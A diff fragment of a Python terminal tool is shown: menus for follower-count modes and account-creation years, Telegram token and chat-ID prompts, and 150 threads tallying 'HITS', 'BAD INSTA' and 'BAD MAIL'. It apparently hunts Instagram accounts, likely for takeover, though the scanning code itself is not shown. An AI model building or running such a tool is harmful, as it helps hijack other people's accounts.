+\033[1;36m│  \033[1;32m[1]\033[0m 🧩 \033[1;32mFILTER MODE\033[0m      ➜ \033[0;37mCustom Filter\033[0m    \033[1;36m│\033[0m
+
+\033[1;36m│  \033[1;33m[2]\033[0m 🔥 \033[1;33mHIGH FOLLOWER\033[0m    ➜ \033[0;37m10+ Followers\033[0m    \033[1;36m│\033[0m
+
+\033[1;36m│  \033[1;34m[3]\033[0m ⚡ \033[1;34mMETA MODE\033[0m        ➜ \033[0;37m5+ Followers\033[0m     \033[1;36m│\033[0m
+
+\033[1;36m│  \033[1;35m[4]\033[0m 👑 \033[1;35mMONI MODE\033[0m        ➜ \033[0;37m12+ Followers\033[0m    \033[1;36m│\033[0m
+
+\033[1;36m│  \033[1;31m[5]\033[0m 💼 \033[1;31mBUSINESS MODE\033[0m    ➜ \033[0;37m18+ Followers\033[0m    \033[1;36m│\033[0m
+
+\033[1;36m│                                              │\033[0m
+\033[1;36m╰──────────────────────────────────────────────╯\033[0m
+""" + C9)
+    
+    while True:
+        try:
+            mode = input(C2 + "Sᴇʟᴇᴄᴛ Mᴏᴅᴇ (1-5): " + C4)
+            if mode == "1":
+                A42 = "FILTER"
+                while True:
+                    try:
+                        A41 = int(input(C1 + "\033[1;36m➜\033[0m \033[1;33mEnter Minimum Followers Required\033[0m \033[1;37m(5-10 Recommended):\033[0m" + C4))
+                        if A41 >= 1:
+                            break
+                        else:
+                            print(C1 + "\033[1;31m✖ Followers must be at least 1!\033[0m")
+                    except ValueError:
+                        print(C1 + "\033[1;31m✖ Enter Numbers Only!\033[0m")
+                break
+            elif mode == "2":
+                A42 = "HIGH_FOLLOWER"
+                A41 = 10
+                print(C2 + f"[+] HIGH FOLLOWER MODE ACTIVE - Minimum Followers: {A41}")
+                break
+            elif mode == "3":
+                A42 = "META"
+                A41 = 5
+                print(C2 + f"[+] META MODE ACTIVE - Minimum Followers: {A41}")
+                break
+            elif mode == "4":
+                A42 = "MONI"
+                A41 = 12
+                print(C2 + f"[+] MONI MODE ACTIVE - Minimum Followers: {A41}")
+                break
+            elif mode == "5":
+                A42 = "BUSINESS"
+                A41 = 18
+                print(C2 + f"[+] BUSINESS MODE ACTIVE - Minimum Followers: {A41}")
+                break
+            else:
+                print(C1 + "\033[1;31m✖ Invalid Choice! Please Select Between 1 - 5.\033[0m")
+        except KeyboardInterrupt:
+            print(C1 + "\n\nCancelled!")
+            sys.exit(0)
+
+def B23():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    print(C4 + """
+      YEAR SELECTION
+  """ + C9)
+    available_years = [2010, 2011, 2012, 2013, 2014, 2015, 2016, 2017, 2018, 2019, 2020, 2021, 2022, 2023, 2024, 2025]
+    print(C3 + "\n 𝘼𝙫𝙖𝙞𝙡𝙖𝙗𝙡𝙚 𝙔𝙚𝙖𝙧𝙨:")
+    for i, year in enumerate(available_years, 1):
+        print(f"   {i}. {year}")
+    print(C4 + "\n" + "─" * 58)
+    while True:
+        try:
+            print(C5 + "\n\033[1;36m❖\033[0m \033[1;35m[?]\033[0m \033[1;33m𝙎𝙚𝙡𝙚𝙘𝙩 𝙎𝙩𝙖𝙧𝙩 𝙔𝙚𝙖𝙧:\033[0m")
+            start_choice = input(C5 + "    \033[1;36m◆\033[0m \033[1;32m𝙎𝙏𝘼𝙍𝙏𝙄𝙉𝙂 𝙔𝙀𝘼𝙍\033[0m \033[1;37m(1-16):\033[0m " + C4)
+            if start_choice.isdigit():
+                start_choice = int(start_choice)
+                if 1 <= start_choice <= 16:
+                    start_year = available_years[start_choice - 1]
+                else:
+                    start_year = start_choice
+            else:
+                start_year = int(start_choice)
+            if start_year not in available_years:
+                print(C5 + f"\033[1;31m❌ 𝖨𝗇𝗏𝖺𝗅𝗂𝖽 𝖸𝖾𝖺𝗋!\033[0m \033[1;37m𝖢𝗁𝗈𝗈𝗌𝖾 𝖥𝗋𝗈𝗆:\033[0m \033[1;33m{available_years}\033[0m")
+                continue
+            print(C5 + "\n\033[1;36m❖\033[0m \033[1;35m[?]\033[0m \033[1;33m𝙀𝙉𝘿 𝙔𝙀𝘼𝙍:\033[0m")
+            end_choice = input(C5 + "    \033[1;36m❖\033[0m \033[1;35m[?]\033[0m \033[1;33m𝙀𝙣𝙩𝙚𝙧 𝙉𝙪𝙢𝙗𝙚𝙧 \033[0m\033[1;37m(1-16)\033[0m \033[1;33m𝙤𝙧 𝙔𝙚𝙖𝙧 𝘿𝙞𝙧𝙚𝙘𝙩𝙡𝙮:\033[0m " + C4)
+            if end_choice.isdigit():
+                end_choice = int(end_choice)
+                if 1 <= end_choice <= 16:
+                    end_year = available_years[end_choice - 1]
+                else:
+                    end_year = end_choice
+            else:
+                end_year = int(end_choice)
+            if end_year not in available_years:
+                print(C5 + f"\033[1;31m❖\033[0m \033[1;35m[✘]\033[0m \033[1;31m𝙄𝙣𝙫𝙖𝙡𝙞𝙙 𝙔𝙚𝙖𝙧!\033[0m \033[1;37m𝘾𝙝𝙤𝙤𝙨𝙚 𝙁𝙧𝙤𝙢:\033[0m \033[1;33m{available_years}\033[0m")
+                continue
+            if start_year > end_year:
+                print(C5 + "\033[1;31m❖\033[0m \033[1;35m[✘]\033[0m \033[1;31m𝙎𝙩𝙖𝙧𝙩 𝙔𝙚𝙖𝙧 𝘾𝙖𝙣𝙣𝙤𝙩 𝘽𝙚 𝙂𝙧𝙚𝙖𝙩𝙚𝙧 𝙏𝙝𝙖𝙣 𝙀𝙣𝙙 𝙔𝙚𝙖𝙧!\033[0m")
+                continue
+            print(C5 + f"\n\033[1;32m❖\033[0m \033[1;35m[✔]\033[0m \033[1;32m𝙎𝙚𝙡𝙚𝙘𝙩𝙚𝙙 𝙍𝙖𝙣𝙜𝙚:\033[0m \033[1;33m{start_year} - {end_year}\033[0m")
+            confirm = input(C5 + "   \033[1;36m❖\033[0m \033[1;35m[?]\033[0m \033[1;33m𝘾𝙤𝙣𝙛𝙞𝙧𝙢?\033[0m \033[1;37m(y/n):\033[0m " + C4).lower()
+            if confirm == 'y':
+                return start_year, end_year
+            else:
+                print(C4 + "\n\033[1;36m❖\033[0m \033[1;34m[↻]\033[0m \033[1;33m𝙍𝙚𝙨𝙩𝙖𝙧𝙩𝙞𝙣𝙜 𝙔𝙚𝙖𝙧 𝙎𝙚𝙡𝙚𝙘𝙩𝙞𝙤𝙣...\033[0m\n")
+                continue
+        except ValueError:
+            print(C1 + "\033[1;31m❖\033[0m \033[1;35m[✘]\033[0m \033[1;31m𝙄𝙣𝙫𝙖𝙡𝙞𝙙 𝙄𝙣𝙥𝙪𝙩!\033[0m \033[1;37m𝙋𝙡𝙚𝙖𝙨𝙚 𝙀𝙣𝙩𝙚𝙧 𝘼 𝙉𝙪𝙢𝙗𝙚𝙧.\033[0m")
+            continue
+        except KeyboardInterrupt:
+            print(C1 + "\n\n\033[1;31m❖\033[0m \033[1;35m[✘]\033[0m \033[1;31m𝘾𝙖𝙣𝙘𝙚𝙡𝙡𝙚𝙙 𝘽𝙮 𝙐𝙨𝙚𝙧!\033[0m")
+            sys.exit(0)
+
+def B24():
+    while True:
+        os.system('cls' if os.name == 'nt' else 'clear')
+        terminal_width = os.get_terminal_size().columns
+        print(f"{C2}𝗛𝗜𝗧𝗦 - [{A7}]{C5} | {C1}𝗕𝗔𝗗 𝗜𝗡𝗦𝗧𝗔 - [{A6}]{C5} | {C4}𝗕𝗔𝗗 𝗠𝗔𝗜𝗟 - [{A10}]{C5} | {C3}𝗠𝗢𝗗𝗘 - [{A42}]{C5} | {C6}𝗠𝗜𝗡 𝗙𝗢𝗟𝗟𝗢𝗪 - [{A41}]")
+        print(' ' * ((terminal_width - len('↪ 𝗗𝗘𝗩𝗘𝗟𝗢𝗣𝗘𝗥 - @AYUSH_HU_BABU')) // 2) + '↪ 𝗗𝗘𝗩𝗘𝗟𝗢𝗣𝗘𝗥 - @AYUSH_HU_YAAR')
+        time.sleep(0.5)
+
+A19 = {
+    "a19_a": False,
+    "a19_b": False,
+    "a19_c": 2,
+    "a19_d": 2010,
+    "a19_e": 2025,
+    "a19_f": True,
+    "a19_g": False
+}
+
+def main():
+    global A39, A40, A19, A41, A42
+    os.system('cls' if os.name == 'nt' else 'clear')
+    print(render('AYUSH', colors=['blue'], align='center'))
+    print(C2 + "by : AYUSH & @AYUSH_HU_YAAR" + C9)
+    print("")
+    
+    B22()
+    
+    A39 = input(C5 + "𝐓𝐨𝐤𝐞𝐧 ➜ " + C4).strip()
+    if not A39:
+        print(C1 + "𝐓𝐨𝐤𝐞𝐧 𝐄𝐦𝐩𝐭𝐲!")
+        sys.exit()
+    
+    A40 = input(C5 + "𝐂𝐇𝐀𝐓 𝐈𝐃 ➜ " + C4).strip()
+    if not A40:
+        print(C1 + "𝐂𝐇𝐀𝐓 𝐈𝐃 𝐄𝐌𝐏𝐓𝐘!")
+        sys.exit()
+    
+    start_year, end_year = B23()
+    A19["a19_a"] = True
+    A19["a19_d"] = start_year
+    A19["a19_e"] = end_year
+    
+    print(C2 + f"\n\033[1;32m❖\033[0m \033[1;35m[✔]\033[0m \033[1;32m𝙔𝙚𝙖𝙧 𝙁𝙞𝙡𝙩𝙚𝙧 𝙀𝙣𝙖𝙗𝙡𝙚𝙙:\033[0m \033[1;33m{start_year} - {end_year}\033[0m")
+    print(C2 + f"\033[1;32m❖\033[0m \033[1;35m[✔]\033[0m \033[1;32m𝙈𝙤𝙙𝙚:\033[0m \033[1;33m{A42}\033[0m \033[1;37m|\033[0m \033[1;32m𝙈𝙞𝙣 𝙁𝙤𝙡𝙡𝙤𝙬𝙚𝙧𝙨:\033[0m \033[1;33m{A41}\033[0m")
+    print(C4 + "─" * 58 + "\n")
+    
+    Thread(target=B24, daemon=True).start()
+    
+    min_id, max_id = B19()
+    B14()
+    
+    global A21, A22, A23, A24
+    B2()
+    B4(A24)
+    Thread(target=B5, daemon=True).start()
+    
+    os.system('cls' if os.name == 'nt' else 'clear')
+    
+    A43 = 150
+    with ThreadPoolExecutor(max_workers=A43) as executor:
+        futures = [executor.submit(B20, min_id, max_id, A39, A40) for _ in range(A43)]
+        try:
+            for future in as_completed(futures):
+                try:
+                    future.result()
+                except:
+                    pass
+        except KeyboardInterrupt:
+            executor.shutdown(wait=False, cancel_futures=True)
+            sys.exit(0)
+
+if __name__ == "__main__":
+    main()
